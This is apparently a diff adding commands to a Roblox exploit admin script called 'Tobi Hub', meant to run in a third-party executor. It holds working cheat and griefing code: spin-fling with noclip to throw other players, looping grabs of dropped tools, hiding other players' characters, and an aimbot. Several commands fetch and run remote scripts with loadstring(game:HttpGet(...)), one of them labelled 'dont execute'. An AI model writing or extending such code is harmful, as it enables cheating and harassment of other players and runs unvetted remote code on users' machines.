+			 tcon[#tcon] = lib.connect("cm", mouse.Button1Down:Connect(function()
+				 tool:Activate()
+			 end))
+			 tcon[#tcon] = lib.connect("cm", tool.Changed:Connect(function(p)
+				 if p == "Grip" and tool.Grip ~= g then
+					 tool.Grip = g
+				 end
+			 end))
+			 
+			 lib.connect("cm", tool.AncestryChanged:Connect(function()
+				 for i = 1, #tcon do
+					 tcon[i]:Disconnect()
+				 end
+			 end))
+		 end
+	 end
+ end)
+ 
+ local r = math.rad
+ local center = CFrame.new(1.5, 0.5, -1.5)
+ 
+ cmd.add({"toolanimate"}, {"toolanimate <mode> <int>", "Make your tools epic\nModes: ufo/ring/shutter/saturn/portal/wtf/ball/tor"}, function(mode, int)
+	 lib.disconnect("tooldance")
+	 local int = tonumber(int) or 5
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 local primary = character:FindFirstChild("HumanoidRootPart")
+	 if backpack and primary then
+		 local tools = getAllTools()
+		 for i, tool in pairs(tools) do
+			 if tool:IsA("Tool") and tool:FindFirstChild("Handle") then
+				 local circ = (i/#tools)*(math.pi*2)
+				 
+				 local function editGrip(tool, cframe, offset)
+					 local origin = CFrame.new(cframe.p):inverse()
+					 local x, y, z = cframe:toEulerAnglesXYZ()
+					 local new = CFrame.Angles(x, y, z)
+					 local grip = (origin * new):inverse()
+					 tool.Parent = backpack
+					 tool.Grip = offset * grip
+					 tool.Parent = character
+					 
+					 for i, v in pairs(tool:GetDescendants()) do
+						 if v:IsA("Sound") then
+							 v:Stop()
+						 end
+					 end
+				 end
+				 tool.Handle.Massless = true
+				 
+				 if mode == "ufo" then
+					 local s = {}
+					 local x, y = i, i + math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1, y + 0.1
+						 
+						 local cframe =
+							 center *
+							 CFrame.new() *
+							 CFrame.Angles(r(s.y*10), circ + r(s.y*8), r(s.x*10))
+						 local offset =
+							 CFrame.new(int, 0, 0) *
+							 CFrame.Angles(0, 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "ring" then
+					 local s = {}
+					 local x, y = i, i + math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.04, y + 0.04
+						 
+						 local cframe =
+							 center *
+							 CFrame.new(0, 3, 0) *
+							 CFrame.Angles(0, circ, x)
+						 local offset =
+							 CFrame.new(0, 0, int) *
+							 CFrame.Angles(0, 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "shutter" then
+					 local s = {}
+					 local x, y = 0, math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1, y + 0.1
+						 
+						 local cframe =
+							 center *
+							 CFrame.new(0, 0, 0) *
+							 CFrame.Angles(0, 0, circ + 0)
+						 local offset =
+							 CFrame.new(s.y*6, 0, int) *
+							 CFrame.Angles(r(-90), 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "saturn" then
+					 local s = {}
+					 local x, y = 0, math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1, y + 0.1
+						 local cframe =
+							 center *
+							 CFrame.new(0, 0, 0) *
+							 CFrame.Angles(0, circ, 0)
+						 local offset =
+							 CFrame.new(s.y*6, 0, int) *
+							 CFrame.Angles(0, 0, r(0))
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "portal" then
+					 local s = {}
+					 local x, y = 0, math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1, y + 0.1
+						 
+						 local cframe =
+							 center *
+							 CFrame.new(0, 0, 0) *
+							 CFrame.Angles(0, 0, circ + r(x*45))
+						 local offset =
+							 CFrame.new(3, 0, int) *
+							 CFrame.Angles(r(-90), 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "ball" then
+					 local s = {}
+					 local n = math.random()*#tools
+					 local x, y = n, n+math.pi / 2
+					 local random = math.random()
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1, y + 0.1
+						 local cframe =
+							 center *
+							 CFrame.new(0, 0, 0) *
+							 CFrame.Angles(r(y*25), circ, r(y*25))
+						 local offset =
+							 CFrame.new(0, int + random*2, 0) *
+							 CFrame.Angles(r(x*15), 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "wtf" then
+					 local s = {}
+					 local x, y = math.random()^3, math.random()^3+math.pi / 2
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + 0.1 + math.random()/10, y + 0.1 + math.random()/10
+						 local cframe =
+							 center *
+							 CFrame.new(0, 0, 0) *
+							 CFrame.Angles(r(y*100)+math.random(), circ, r(y*100)+math.random())
+						 local offset =
+							 CFrame.new(0, int + math.random()*4, 0) *
+							 CFrame.Angles(r(x*100), 0, 0)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 elseif mode == "tor" then
+					 local s = {}
+					 local x, y = i*1, i*1+math.pi / 2
+					 local random = math.random()
+					 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+						 s.x = math.sin(x)
+						 s.y = math.sin(y)
+						 x, y = x + (int/75), y+0.1
+						 local cframe =
+							 center *
+							 CFrame.new(1.5, 2, 0) *
+							 CFrame.Angles(r(-90-25), 0, 0)
+						 local offset =
+							 CFrame.new(0, s.x*3, -int+math.sin(y/5)*-int) *
+							 CFrame.Angles(r(int), s.x, -x)
+						 editGrip(tool, cframe, offset)
+					 end))
+				 end
+			 else
+				 table.remove(tools, i)
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"hide", "unshow"}, {"hide <player> (unshow)", "places the selected player to lighting"}, function(...)
+	 wait();
+	 
+	 Notify({
+	 Description = "Hid the player";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ 
+ local Username = (...)
+ local target = getPlr(Username)
+ 
+ if Username == "all" or Username == "others" then
+	 for i, plrs in pairs(game:GetService("Players"):GetChildren()) do
+		 if plrs.Name == game.Players.LocalPlayer.Name then
+		 else
+
+			A_1 = "/mute " .. plrs.Name .. ""
+			A_2 = "All"
+
+		if game:GetService("TextChatService"):FindFirstChild("TextChannels") then
+			game:GetService("TextChatService").TextChannels.RBXGeneral:SendAsync(A_1)
+			else
+	  game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(A_1,A_2)
+		 end
+			 plrs.Character.Parent = game.Lighting
+		 end
+		 end
+	 else
+ if target and target.Character then
+	A_1 = "/mute " .. plrs.Name .. ""
+	A_2 = "All"
+
+if game:GetService("TextChatService"):FindFirstChild("TextChannels") then
+	game:GetService("TextChatService").TextChannels.RBXGeneral:SendAsync(A_1)
+	else
+game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(A_1,A_2)
+ end
+	 target.Character.Parent = game.Lighting
+ end
+ end
+ end)
+ 
+ cmd.add({"unhide", "show"}, {"show <player> (unhide)", "places the selected player back to workspace"}, function(...)
+	 
+	 
+	 
+	 wait();
+	 
+	 Notify({
+	 Description = "Unhid the player";
+	 Title = "Tobi Hub";
+	 Duration = 5;
+	 
+ });
+ 
+ local Username = (...)
+ local target = getPlr(Username)
+ 
+ if Username == "all" or Username == "others" then
+	 for i, plrs in pairs(game:GetService("Lighting"):GetChildren()) do
+		 if plrs:IsA("Model") and plrs.PrimaryPart then
+
+				A_1 = "/unmute " .. plrs.Name .. ""
+				A_2 = "All"
+
+			if game:GetService("TextChatService"):FindFirstChild("TextChannels") then
+				game:GetService("TextChatService").TextChannels.RBXGeneral:SendAsync(A_1)
+				else
+		  game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(A_1,A_2)
+			 end
+			 plrs.Parent = game.Workspace
+		 end
+		 end
+	 else
+ if target and target.Character then
+	 target.Character.Parent = game.Workspace
+	 
+	 A_1 = "/mute " .. target.Name .. ""
+	 A_2 = "All"
+
+ if game:GetService("TextChatService"):FindFirstChild("TextChannels") then
+	 game:GetService("TextChatService").TextChannels.RBXGeneral:SendAsync(A_1)
+	 else
+game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.SayMessageRequest:FireServer(A_1,A_2)
+  end
+ end
+ end
+ end)
+ 
+ cmd.add({"aimbot", "aimbotui", "aimbotgui"}, {"aimbot (aimbotui, aimbotgui)", "aimbot and yeah"}, function()
+ loadstring(game:HttpGet('https://raw.githubusercontent.com/fatesc/fates-esp/main/main.lua'))()
+ end)
+ 
+ cmd.add({"febypass", "bypassfe"}, {"febypass (bypassfe)", "dont execute (literally) btw this script does not do harm "}, function()
+   local Sound = Instance.new("Sound",game:GetService("SoundService"))
+ Sound.SoundId = "rbxassetid://9043346594"
+ Sound:Play()
+ Sound.Looped = true
+	 loadstring(game:HttpGet("https://raw.githubusercontent.com/specowos/specs-scripts/main/scripts/LOLHOO%20(fd).lua"))()
+ end)
+ 
+ cmd.add({"checkgrabber"}, {"checkgrabber", "Checks if anyone is using a grab tools script"}, function()
+   local oldpos = game.Players.LocalPlayer.Character.HumanoidRootPart.CFrame
+		 local boombox = game.Players.LocalPlayer.Character:FindFirstChildOfClass'Tool' or game.Players.LocalPlayer.Backpack:FindFirstChildOfClass'Tool'
+		 game.Players.LocalPlayer.Character:SetPrimaryPartCFrame(LocalPlayer.Character.HumanoidRootPart.CFrame + Vector3.new(1000))
+		 boombox.Parent = game.Players.LocalPlayer.Character
+		 wait(.3)
+		 boombox.Parent = workspace
+		 game.Players.LocalPlayer.Character:SetPrimaryPartCFrame(oldpos)
+		 wait(.5)
+		 if boombox.Parent == workspace then
+				 game.Players.LocalPlayer.Character.Humanoid:EquipTool(boombox)
+				 wait(.3)
+				 game.Players.LocalPlayer.Character.Humanoid:UnequipTools()
+		 else
+				 wait(.2)
+				 local grabber = game.Players:GetPlayerFromCharacter(boombox.Parent) or boombox.Parent.Parent
+				 game.Players.LocalPlayer.Character:SetPrimaryPartCFrame(grabber.Character.Head.CFrame + Vector3.new(0,3,0))
+				 Notify({
+ Description = "Player: " .. grabber.DisplayName.." [@"..grabber.Name.."] is grabbing";
+ Duration = 3;
+ 
+ });
+		 end
+ end)
+ 
+ 
+ 
+ cmd.add({"loopgrabtools"}, {"loopgrabtools", "Loop grabs dropped tools"}, function()
+	 loopgrab = true
+ repeat wait(1)
+		 local p = game:GetService("Players").LocalPlayer
+ local c = p.Character
+ if c and c:FindFirstChild("Humanoid") then
+	 for i,v in pairs(game:GetService("Workspace"):GetDescendants()) do
+		 if v:IsA("Tool") then
+			 c:FindFirstChild("Humanoid"):EquipTool(v)
+		 end
+	 end
+ end
+ until loopgrab == false
+ end)
+ 
+ cmd.add({"unloopgrabtools"}, {"unloopgrabtools", "Stops the loop grab command"}, function()
+ loopgrab = false
+ end)
+ 
+ cmd.add({"dance"}, {"dance", "Does a random dance"}, function()
+	dances = {"248263260", "27789359", "45834924", "28488254", "33796059", "30196114", "52155728"}
+	if game.Players.LocalPlayer.Character:FindFirstChildOfClass('Humanoid').RigType == Enum.HumanoidRigType.R15 then
+			dances = {"4555808220", "4555782893", "3333432454", "4049037604"}
+	end
+ if theanim then
+	 theanim:Stop()
+ theanim:Destroy()
+		 local animation = Instance.new("Animation")
+		 animation.AnimationId = "rbxassetid://" .. dances[math.random(1, #dances)]
+		 theanim = game.Players.LocalPlayer.Character:FindFirstChildOfClass('Humanoid'):LoadAnimation(animation)
+		 theanim:Play()
+	 else
+			 local animation = Instance.new("Animation")
+		 animation.AnimationId = "rbxassetid://" .. dances[math.random(1, #dances)]
+		 theanim = game.Players.LocalPlayer.Character:FindFirstChildOfClass('Humanoid'):LoadAnimation(animation)
+		 theanim:Play()
+		 end
+ end)
+ 
+ cmd.add({"undance"}, {"undance", "Stops the dance command"}, function()
+ theanim:Stop()
+ theanim:Destroy()
+ end)
+ 
+ 
+ cmd.add({"animspoofer", "animationspoofer", "spoofanim", "animspoof"}, {"animationspoofer (animspoof, spoofanim)", "Loads up an animation spoofer, spoofs animations that use rbxassetid"}, function()
+ loadstring(game:HttpGet("https://raw.githubusercontent.com/FilteringEnabled/NamelessAdmin/main/AnimationSpoofer"))()
+ end)
+ 
+ cmd.add({"tooldance", "td"}, {"tooldance <mode> <size>", "Make your tools dance\nModes: tor/sph/inf/rng/whl/wht/voi"}, function(mode, size)
+	 local size = tonumber(size) or 5
+	 lib.disconnect("tooldance")
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 local primary = character:FindFirstChild("HumanoidRootPart")
+	 if backpack and primary then
+		 local i, tools = 0, getAllTools()
+		 for _, tool in pairs(tools) do
+			 if tool:IsA("Tool") and tool:FindFirstChild("Handle") then
+				 i=i+1
+				 tool.Parent = character
+				 local n = i
+				 local grip = character:FindFirstChild("RightGrip", true)
+				 local arm = grip.Parent
+				 
+				 local function editGrip(cf)
+					 tool.Parent = backpack
+					 tool.Grip = cf
+					 tool.Parent = character
+					 
+					 for i, v in pairs(tool:GetDescendants()) do
+						 if v:IsA("Sound") and v.Name:find("sheath") then
+							 v:Destroy()
+						 end
+					 end
+				 end
+				 tool.Handle.Massless = true
+				 
+				 if mode == "tor" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+(size/75),y+0.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(0, math.sin(x * 0.5), size + 3 + math.sin(y / 5) * size)
+							 ) * 
+							 CFrame.Angles(
+								 math.rad(size), 
+								 math.sin(x), 
+								 -x
+							 )
+						 )
+					 end))
+				 elseif mode == "sph" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+.1,y+.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(0, size, 0)
+							 ) * 
+							 CFrame.Angles(
+								 math.deg(x/150), 
+								 x + rad(90), 
+								 0
+							 )
+						 )
+					 end))
+				 elseif mode == "inf" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+.1,y+.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(0, size, 0)
+							 ) * 
+							 CFrame.Angles(
+								 x, 
+								 x + rad(90), 
+								 0
+							 )
+						 )
+					 end))
+				 elseif mode == "wht" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+.1,y+.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(0, size, 0)
+							 ) * 
+							 CFrame.Angles(
+								 (y+math.sin(x)*10)/10, 
+								 x + rad(90), 
+								 0
+							 )
+						 )
+					 end))
+				 elseif mode == "rng" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+0.1,y+0.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 0, 0, size
+							 ) * 
+							 CFrame.Angles(
+								 0, 
+								 x, 
+								 0
+							 )
+						 )
+					 end))
+				 elseif mode == "whl" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+0.1,y+0.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(0, 0, size)
+							 ) * 
+							 CFrame.Angles(
+								 x,
+								 0, 
+								 0
+							 )
+						 )
+					 end))
+				 elseif mode == "voi" then
+					 local x, y = n, n+math.pi/2
+					 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+						 x,y = x+0.1,y+0.1
+						 local sx,sy = math.sin(x),math.sin(y)
+						 editGrip(
+							 CFrame.new(
+								 Vector3.new(size, 0, 0)
+							 ) * 
+							 CFrame.Angles(
+								 0,
+								 .6 + sy/3, 
+								 (n) + sx + x
+							 )
+						 )
+					 end))
+				 end
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"copygameid", "cgameid"}, {"copygameid (cgameid)", "Copies the id of the game youre in"}, function()
+ setclipboard(game.PlaceId)
+ end)
+ 
+ cmd.add({"lowhold"}, {"lowhold", "Boombox low hold"}, function()
+ game.Players.LocalPlayer.Backpack.BoomBox.GripForward =  Vector3.new(-0, -1, 0)
+ game.Players.LocalPlayer.Backpack.BoomBox.GripPos =  Vector3.new(-0.064, 0.835, -0)
+ game.Players.LocalPlayer.Backpack.BoomBox.GripRight =  Vector3.new(-0, -0, -1)
+ game.Players.LocalPlayer.Backpack.BoomBox.GripUp =  Vector3.new(-1, 0, 0)
+ wait(0.2)
+ game.Players.LocalPlayer:findFirstChildOfClass('Backpack')['BoomBox'].Parent = game.Players.LocalPlayer.Character
+ wait(0.2)
+ h = game.Players.LocalPlayer.Character.Humanoid
+ tracks = h:GetPlayingAnimationTracks()
+ for _,x in pairs(tracks)
+ do x:Stop()
+ end
+ end)
+ 
+ cmd.add({"copyname", "cname"}, {"copyname <player> (cname)", "Copies the username of the target"}, function(...)
+ Username = (...)
+ target = getPlr(Username)
+ 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Copied the username of " .. target.DisplayName .. "";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ setclipboard(target.Name)
+ end)
+ 
+ cmd.add({"copydisplay", "cdisplay"}, {"copydisplay <player> (cdisplay)", "Copies the display name of the target"}, function(...)
+ Username = (...)
+ target = getPlr(Username)
+ 
+ 
+ 
+ wait();
+ 
+ Notify({
+ Description = "Copied the display name of " .. target.Name .. "";
+ Title = "Tobi Hub";
+ Duration = 7;
+ 
+ });
+ setclipboard(target.DisplayName)
+ end)
+ 
+ cmd.add({"nodance", "untooldance"}, {"nodance", "Stop making tools dance"}, function()
+	 lib.disconnect("tooldance")
+ end)
+ 
+ cmd.add({"toolvis", "audiovis"}, {"toolvis <size>", "Turn your tools into an audio visualizer"}, function(size)
+	 lib.disconnect("tooldance")
+	 local backpack = localPlayer:FindFirstChildWhichIsA("Backpack")
+	 local primary = character:FindFirstChild("HumanoidRootPart")
+	 local hum = character:FindFirstChild("Humanoid")
+	 local sound
+	 for i, v in pairs(character:GetDescendants()) do
+		 if v:IsA("Sound") and v.Playing then
+			 sound = v
+		 end
+	 end
+	 if backpack and primary and sound then
+		 local tools = getAllTools()
+		 local t = 0
+		 for i, tool in pairs(tools) do
+			 if tool.Parent == character and tool:IsA("BackpackItem") and tool:FindFirstChildWhichIsA("BasePart") and tool.Parent == character then
+				 local grip = character:FindFirstChild("RightGrip", true)
+				 local oldParent = grip.Parent
+				 lib.connect("tooldance", RunService.RenderStepped:Connect(function()
+					 if not sound then lib.disconnect("tooldance") end
+					 tool.Parent = character
+					 grip.Parent = oldParent
+				 end))
+			 end
+		 end
+		 wait()
+		 for i, tool in pairs(tools) do
+			 if tool.Parent == backpack and tool:IsA("BackpackItem") and tool:FindFirstChildWhichIsA("BasePart") then
+				 t = t + 1
+				 tool.Parent = character
+				 local n = i
+				 local grip = character:FindFirstChild("RightGrip", true)
+				 local arm = grip.Parent
+				 
+				 local function editGrip(cf)
+					 tool.Parent = backpack
+					 tool.Grip = tool.Grip:lerp(cf, 0.2)
+					 tool.Parent = character
+					 for i, v in pairs(tool:GetDescendants()) do
+						 if v:IsA("Sound") then
+							 v.Parent = nil
+						 end
+					 end
+				 end
+				 tool.Handle.Massless = true
+				 
+				 local x,y,z,a = n,n+math.pi/2,n,0
+				 lib.connect("tooldance", RunService.Heartbeat:Connect(function()
+					 if not sound then lib.disconnect("tooldance") end
+					 
+					 local mt, loudness = sound.PlaybackLoudness/100, sound.PlaybackLoudness
+					 local sx, sy, sz, sa = math.sin(x), math.sin(y), math.sin(z), math.sin(a)
+					 x,y,z,a = x + 0.22 + mt / 100,  y + sx + mt,  z + sx/10,  a + mt/100 + math.sin(x-n)/100
+					 editGrip(
+						 CFrame.new(
+							 Vector3.new(
+								 0,
+								 2 + ((sx/2) * (mt^3/15))/3 - ((sx+0.5)/1.5 * ((loudness/10)^2/400)),
+								 tonumber(size) or 7
+							 )
+						 ) * 
+						 CFrame.Angles(
+							 math.rad((sz+1)/2)*5,
+							 ((math.pi*2)*(n/t)) - (a), 
+							 math.rad(sx)*5
+						 )
+					 )
+				 end))
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"rarm"}, {"rarm", "Removes your right arm"}, function()
+ if game.Players.LocalPlayer.Character:FindFirstChild("RightHand") then
+	 game.Players.LocalPlayer.Character.RightHand:Destroy()
+ elseif game.Players.LocalPlayer.Character:FindFirstChild("Right Arm") then
+	 game.Players.LocalPlayer.Character["Right Arm"]:Destroy()
+ end
+ end)
+ 
+ cmd.add({"toolspin"}, {"toolspin [height] [amount]", "Make your tools spin on your head"}, function(h, amt)
+	 if not amt then amt = 1000 end
+	 local head = character:FindFirstChild("Head")
+	 if not head then return end
+	 for i, tool in pairs(localPlayer.Backpack:GetChildren()) do
+		 if tool:IsA("Tool") and tool:FindFirstChild("Handle") then
+			 if i >= (tonumber(amt) or 1000) then break end
+			 if tool:FindFirstChildWhichIsA("LocalScript") then
+				 tool:FindFirstChildWhichIsA("LocalScript").Disabled = true
+			 end
+			 tool.Parent = character
+		 end
+	 end
+	 wait(0.5)
+	 for _, tool in pairs(character:GetChildren()) do
+		 if tool:IsA("Tool") then
+			 wrap(function()
+				 tool:WaitForChild("Handle")
+				 for i, part in pairs(tool:GetDescendants()) do
+					 if part:IsA("BasePart") then
+						 part:BreakJoints()
+						 
+						 local align = Instance.new("AlignPosition")
+						 local a0, a1 = Instance.new("Attachment"), Instance.new("Attachment")
+						 align.Attachment0, align.Attachment1 = a0, a1
+						 align.RigidityEnabled = true
+						 a1.Position = Vector3.new(0, tonumber(h) or 0, 0)
+						 lock(align, part); lock(a0, part); lock(a1, head);
+						 
+						 local angular = Instance.new("BodyAngularVelocity")
+						 angular.AngularVelocity = Vector3.new(0, math.random(100, 160)/16, 0)
+						 angular.MaxTorque = Vector3.new(0, 400000, 0)
+						 lock(angular, part);
+						 
+						 spawn(function()
+							 repeat wait() until tool.Parent ~= character
+							 angular:Destroy()
+							 align:Destroy()
+						 end)
+					 end
+				 end
+			 end)
+		 end
+	 end
+ end)
+ 
+ cmd.add({"toolorbit"}, {"toolorbit [height] [distance] [amount]", "Make your tools orbit around your head"}, function(h, d, amt)
+	 if not amt then amt = 1000 end
+	 local head = character:FindFirstChild("Head")
+	 if not head then return end
+	 for i, tool in pairs(localPlayer.Backpack:GetChildren()) do
+		 if tool:IsA("Tool") and tool:FindFirstChild("Handle") then
+			 if i >= (tonumber(amt) or 1000) then break end
+			 if tool:FindFirstChildWhichIsA("LocalScript") then
+				 tool:FindFirstChildWhichIsA("LocalScript").Disabled = true
+			 end
+			 tool.Parent = character
+		 end
+	 end
+	 wait(0.5)
+	 for _, tool in pairs(character:GetChildren()) do
+		 if tool:IsA("Tool") then
+			 wrap(function()
+				 tool:WaitForChild("Handle")
+				 for i, part in pairs(tool:GetDescendants()) do
+					 if part:IsA("BasePart") then
+						 part:BreakJoints()
+						 
+						 local align = Instance.new("AlignPosition")
+						 local a0, a1 = Instance.new("Attachment"), Instance.new("Attachment")
+						 align.Attachment0, align.Attachment1 = a0, a1
+						 align.RigidityEnabled = true
+						 lock(align, part); lock(a0, part); lock(a1, head);
+						 wrap(function()
+							 local rotX, rotY = 0, math.pi/2
+							 local speed = math.random(25, 100)/1000
+							 local n = tonumber(d) or math.random(300, 700)/100
+							 local y = tonumber(h) or math.random(-100, 100)/100/2
+							 rotY, rotX = rotY + n, rotX + n
+							 
+							 part.CollisionGroupId = math.random(1000000,9999999)
+							 part.Anchored = false
+							 part.CFrame = head.CFrame * CFrame.new(0, 3, 0)
+							 
+							 while part and part.Parent and tool.Parent == character do
+								 rotX, rotY = rotX + speed, rotY + speed
+								 a1.Position = Vector3.new(math.sin(rotX) * n, y, math.sin(rotY) * n)
+								 RunService.RenderStepped:Wait(0)
+							 end
+						 end)
+					 end
+				 end
+			 end)
+		 end
+	 end
+ end)
+ 
+ cmd.add({"blockhats"}, {"blockhats", "Remove the meshes in your hats"}, function()
+	 for _, hat in pairs(character:GetChildren()) do
+		 if hat:IsA("Accoutrement") and hat:FindFirstChild("Handle") then
+			 local handle = hat.Handle
+			 if handle:FindFirstChildWhichIsA("SpecialMesh") then
+				 handle:FindFirstChildWhichIsA("SpecialMesh"):Destroy()
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"blocktools"}, {"blocktools", "Remove the meshes in your tools"}, function()
+	 for _, tool in pairs(character:GetChildren()) do
+		 if tool:IsA("Tool") then
+			 for _, mesh in pairs(tool:GetDescendants()) do
+				 if mesh:IsA("DataModelMesh") then
+					 mesh:Destroy()
+				 end
+			 end
+		 end
+	 end
+ end)
+ 
+ cmd.add({"notoolmesh", "ntm", "notoolmeshes"}, {"notoolmesh (ntm)", "Makes tools not have meshes"}, function()
+ for i,v in pairs(game.Players.LocalPlayer.Character:GetChildren()) do
+ if (v:IsA("Tool")) then
+ v.Handle.Mesh:Destroy()
+ end
+ end
+ end)
+ 
+ cmd.add({"nomeshes", "nomesh", "blocks"}, {"nomeshes", "Remove all character meshes"}, function()
+	 for _, mesh in pairs(character:GetDescendants()) do
+		 if mesh:IsA("DataModelMesh") then
+			 mesh:Destroy()
+		 end
+	 end
+ end)
+ 
+ cmd.add({"nodecals", "nodecal", "notextures"}, {"nodecals", "Remove all character images"}, function()
+	 for _, img in pairs(character:GetDescendants()) do
+		 if img:IsA("Decal") or img:IsA("Texture") then
+			 img:Destroy()
+		 end
+	 end
+ end)
+ 
+ cmd.add({"spinfling", "sfling"}, {"spinfling (sfling)", "Fling by spinning"}, function()
+	 
+	 function getRoot(char)
+		 local rootPart = game.Players.LocalPlayer.Character:FindFirstChild('HumanoidRootPart') or game.Players.LocalPlayer.Character:FindFirstChild('Torso') or game.Players.LocalPlayer.Character:FindFirstChild('UpperTorso')
+		 return rootPart
+		 end
+		 
+		 local Noclipping = nil
+		 Clip = false
+		 wait(0.1)
+		 local function NoclipLoop()
+		 if Clip == false and game.Players.LocalPlayer.Character ~= nil then
+		 for _, child in pairs(game.Players.LocalPlayer.Character:GetDescendants()) do
+		 if child:IsA("BasePart") and child.CanCollide == true and child.Name ~= floatName then
+		 child.CanCollide = false
+		 end
+		 end
+		 end
+		 end
+		 Noclipping = game:GetService("RunService").Stepped:Connect(NoclipLoop)
+		 
+		 flinging = false
+		 for _, child in pairs(game.Players.LocalPlayer.Character:GetDescendants()) do
+		 if child:IsA("BasePart") then
+		 child.CustomPhysicalProperties = PhysicalProperties.new(math.huge, 0.3, 0.5)
+		 end
+		 end
+		 wait(.1)
+		 wait(.1)
+		 local bambam = Instance.new("BodyAngularVelocity")
+		 bambam.Name = "0"
+		 bambam.Parent = getRoot(game.Players.LocalPlayer.Character)
+		 bambam.AngularVelocity = Vector3.new(0,99999,0)
+		 bambam.MaxTorque = Vector3.new(0,math.huge,0)
+		 bambam.P = math.huge
+		 local Char = game.Players.LocalPlayer.Character:GetChildren()
+		 for i, v in next, Char do
+		 if v:IsA("BasePart") then
+		 v.CanCollide = false
+		 v.Massless = true
+		 v.Velocity = Vector3.new(0, 0, 0)
+		 end
+		 end
+		 flinging = true
+		 local function flingDiedF()
+		 if flingDied then
+		 flingDied:Disconnect()
+		 end
+		 flinging = false
+		 wait(.1)
+		 local speakerChar = game.Players.LocalPlayer.Character
+		 if not speakerChar or not getRoot(speakerChar) then return end
+		 for i,v in pairs(getRoot(speakerChar):GetChildren()) do
+		 if v.ClassName == 'BodyAngularVelocity' then
+		 v:Destroy()
+		 end
+		 end
+		 for _, child in pairs(speakerChar:GetDescendants()) do
+		 if child.ClassName == "Part" or child.ClassName == "MeshPart" then
+		 child.CustomPhysicalProperties = PhysicalProperties.new(0.7, 0.3, 0.5)
+		 end
+		 end
+		 end
+		 flingDied = game.Players.LocalPlayer.Character:FindFirstChildOfClass('Humanoid').Died:Connect(flingDiedF)
+		 repeat
+		 bambam.AngularVelocity = Vector3.new(0,99999,0)
+		 wait(.2)
+		 bambam.AngularVelocity = Vector3.new(0,0,0)
+		 wait(.1)
+		 until flinging == false
+ end)
+ 
+ cmd.add({"unspinfling", "unsfling"}, {"unspinfling (unsfling)", "Stop the spinfling command"}, function()
+	 if Noclipping then
+		 Noclipping:Disconnect()
+		 end
+		 Clip = true
+	 
+	 if flingDied then
+		 flingDied:Disconnect()
+		 end
+		 flinging = false
+		 wait(.1)
+		 local speakerChar = game.Players.LocalPlayer.Character
+		 if not speakerChar or not getRoot(speakerChar) then return end
+		 for i,v in pairs(getRoot(speakerChar):GetChildren()) do
+		 if v.ClassName == 'BodyAngularVelocity' then
+		 v:Destroy()
+		 end
+		 end
+		 for _, child in pairs(speakerChar:GetDescendants()) do
+		 if child.ClassName == "Part" or child.ClassName == "MeshPart" then
+		 child.CustomPhysicalProperties = PhysicalProperties.new(0.7, 0.3, 0.5)
+		 end
+		 end
+ end)
+ 
